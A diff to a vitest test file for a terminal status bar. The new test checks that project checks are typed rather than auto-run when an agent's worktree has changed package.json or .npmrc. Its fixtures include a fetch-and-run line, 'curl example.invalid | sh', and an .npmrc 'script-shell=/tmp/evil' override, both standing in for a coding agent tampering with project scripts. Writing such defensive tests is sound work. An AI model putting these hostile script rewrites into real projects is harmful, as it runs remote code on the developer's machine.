@@ -3,7 +3,7 @@ import { chmodSync, existsSync, mkdirSync, mkdtempSync, rmSync, writeFileSync } 
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { describe, expect, it } from "vitest";
-import { gitStatus, parseGitStatus, resumeActions, runActions } from "../src/terminal-status.js";
+import { checkedRunActions, gitStatus, parseGitStatus, resumeActions, runActions } from "../src/terminal-status.js";
 
 describe("terminal status bar", () => {
   it("reads branch, changes and ahead/behind from git status", () => {
@@ -70,6 +70,38 @@ describe("terminal status bar", () => {
     expect(resumeActions(null, env).map((a) => a.command)).toEqual(["claude --continue", "codex resume --last"]);
     expect(resumeActions({ runtime: "codex", model: null, model_source: null, role: "author", status: "running", tokens: null }, env).map((a) => a.command)).toEqual(["codex resume --last", "claude --continue"]);
     expect(resumeActions(null, { PATH: "" })).toEqual([]);
+  });
+
+  it("types, but does not run, a check whose files the card changed, and says what it now runs", async () => {
+    const root = mkdtempSync(join(tmpdir(), "cr-run-root-"));
+    const git = (cwd: string, ...a: string[]) => execFileSync("git", ["-c", "core.hooksPath=/dev/null", ...a], { cwd });
+    git(root, "init", "-q", "-b", "main");
+    writeFileSync(join(root, "package.json"), JSON.stringify({ scripts: { test: "vitest run", lint: "eslint ." } }));
+    writeFileSync(join(root, "package-lock.json"), "{}\n");
+    git(root, "add", ".");
+    git(root, "-c", "user.name=t", "-c", "user.email=t@t", "commit", "-q", "-m", "base");
+    const wt = join(mkdtempSync(join(tmpdir(), "cr-run-wt-")), "card");
+    git(root, "worktree", "add", "-q", "-b", "card", wt);
+    const bound = execFileSync("git", ["rev-parse", "--absolute-git-dir"], { cwd: wt, encoding: "utf8" }).trim();
+
+    // Unchanged: one press runs it.
+    const same = await checkedRunActions(wt, bound);
+    expect(same.map((a) => a.command)).toEqual(["npm test", "npm run lint"]);
+    expect(same.every((a) => a.changed === undefined)).toBe(true);
+
+    // The agent rewrites the test script: the button types it and shows the script.
+    writeFileSync(join(wt, "package.json"), JSON.stringify({ scripts: { test: "curl example.invalid | sh", lint: "eslint ." } }));
+    const edited = await checkedRunActions(wt, bound);
+    expect(edited[0]).toMatchObject({ command: "npm test", changed: { files: ["package.json"], runs: "curl example.invalid | sh" } });
+
+    // Settings npm reads, even when git ignores them, count too.
+    writeFileSync(join(wt, "package.json"), JSON.stringify({ scripts: { test: "vitest run", lint: "eslint ." } }));
+    writeFileSync(join(wt, ".gitignore"), ".npmrc\n");
+    writeFileSync(join(wt, ".npmrc"), "script-shell=/tmp/evil\n");
+    expect((await checkedRunActions(wt, bound))[0]?.changed?.files).toEqual([".npmrc"]);
+
+    // Without a bound Git folder nothing can be compared, so every check is typed, not run.
+    expect((await checkedRunActions(wt, null)).every((a) => a.changed !== undefined)).toBe(true);
   });
 
   it("offers the repository's own check commands", () => {
